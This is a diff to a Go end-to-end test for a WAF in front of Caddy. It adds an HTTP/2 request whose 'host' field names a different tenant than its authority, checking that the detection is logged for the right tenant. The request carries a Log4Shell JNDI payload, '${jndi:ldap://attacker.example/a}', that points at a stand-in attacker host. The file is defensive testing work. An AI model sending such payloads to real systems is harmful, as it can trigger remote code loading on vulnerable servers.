@@ -10,6 +10,7 @@ package server
 import (
 	"bytes"
 	"context"
+	"crypto/tls"
 	"errors"
 	"fmt"
 	"maps"
@@ -18,9 +19,13 @@ import (
 	"os/exec"
 	"path/filepath"
 	"slices"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
+
+	"golang.org/x/net/http2"
+	"golang.org/x/net/http2/hpack"
 
 	"github.com/footprintai/containarium/internal/app"
 	"github.com/footprintai/containarium/internal/audit"
@@ -152,6 +157,11 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 	c.Expect(t, hits, "alice, BLOCK with a long URI", aliceHost, longURI, http.StatusForbidden, false)
 	c.Expect(t, hits, "alice, BLOCK", aliceHost, caddytest.Log4Shell(t, aliceHost), http.StatusForbidden, false)
 	c.Expect(t, hits, "bob, DETECT", bobHost, caddytest.Log4Shell(t, bobHost), http.StatusOK, true)
+	// A regular "host" field naming alice beside an authority naming bob: the
+	// request is bob's, and so is its detection (#4092).
+	if status := h2Log4ShellWithHostField(t, c, bobHost, aliceHost); status != http.StatusOK {
+		t.Fatalf("bob over HTTP/2: status %d", status)
+	}
 	c.Expect(t, hits, "bob, harmless", bobHost, caddytest.Request(bobHost, "GET", "", ""), http.StatusOK, true)
 
 	// check collects through read and expects exactly the two blocks and the
@@ -170,7 +180,7 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 			}
 			return n
 		}
-		for deadline := time.Now().Add(20 * time.Second); requests() < 3 && time.Now().Before(deadline); time.Sleep(200 * time.Millisecond) {
+		for deadline := time.Now().Add(20 * time.Second); requests() < 4 && time.Now().Before(deadline); time.Sleep(200 * time.Millisecond) {
 			collector.poll(context.Background())
 		}
 		// Another poll finds nothing new.
@@ -189,7 +199,7 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 		}
 		want := map[string]int{
 			"network_policy.waf_block alice " + aliceHost: 2,
-			"network_policy.waf_detect bob " + bobHost:    1,
+			"network_policy.waf_detect bob " + bobHost:    2,
 		}
 		if !maps.Equal(got, want) {
 			t.Errorf("requests = %v, want %v", got, want)
@@ -262,4 +272,57 @@ func TestWAFRealCaddy_Audit(t *testing.T) {
 			t.Errorf("after the end: %d messages, %v", len(again.Messages), err)
 		}
 	})
+}
+
+// h2Log4ShellWithHostField sends a Log4Shell probe over HTTP/2 to authority,
+// with a regular "host" field naming other, which Go's client never sends.
+func h2Log4ShellWithHostField(t *testing.T, c *caddytest.Caddy, authority, other string) int {
+	t.Helper()
+	// The certificate comes from the Caddy under test's own throwaway CA.
+	conn, err := tls.Dial("tcp", c.TLSAddr, &tls.Config{ServerName: authority, NextProtos: []string{"h2"}, InsecureSkipVerify: true}) // #nosec G402 -- test client for a throwaway local CA
+	if err != nil {
+		t.Fatalf("dial: %v", err)
+	}
+	defer func() { _ = conn.Close() }()
+	_ = conn.SetDeadline(time.Now().Add(20 * time.Second))
+	if _, err := conn.Write([]byte(http2.ClientPreface)); err != nil {
+		t.Fatalf("preface: %v", err)
+	}
+	framer := http2.NewFramer(conn, conn)
+	framer.ReadMetaHeaders = hpack.NewDecoder(4096, nil)
+	if err := framer.WriteSettings(); err != nil {
+		t.Fatalf("settings: %v", err)
+	}
+	var block bytes.Buffer
+	encoder := hpack.NewEncoder(&block)
+	for _, f := range []hpack.HeaderField{
+		{Name: ":method", Value: "GET"}, {Name: ":scheme", Value: "https"},
+		{Name: ":authority", Value: authority}, {Name: ":path", Value: "/"},
+		{Name: "host", Value: other},
+		{Name: "user-agent", Value: "waf-e2e"}, {Name: "accept", Value: "*/*"},
+		{Name: "x-api-version", Value: "${jndi:ldap://attacker.example/a}"},
+	} {
+		if err := encoder.WriteField(f); err != nil {
+			t.Fatalf("encode: %v", err)
+		}
+	}
+	if err := framer.WriteHeaders(http2.HeadersFrameParam{StreamID: 1, BlockFragment: block.Bytes(), EndStream: true, EndHeaders: true}); err != nil {
+		t.Fatalf("headers: %v", err)
+	}
+	for {
+		frame, err := framer.ReadFrame()
+		if err != nil {
+			t.Fatalf("read: %v", err)
+		}
+		switch f := frame.(type) {
+		case *http2.MetaHeadersFrame:
+			status, err := strconv.Atoi(f.PseudoValue("status"))
+			if err != nil {
+				t.Fatalf("status: %v", err)
+			}
+			return status
+		case *http2.RSTStreamFrame:
+			t.Fatalf("the server reset the stream: %v", f.ErrCode)
+		}
+	}
 }
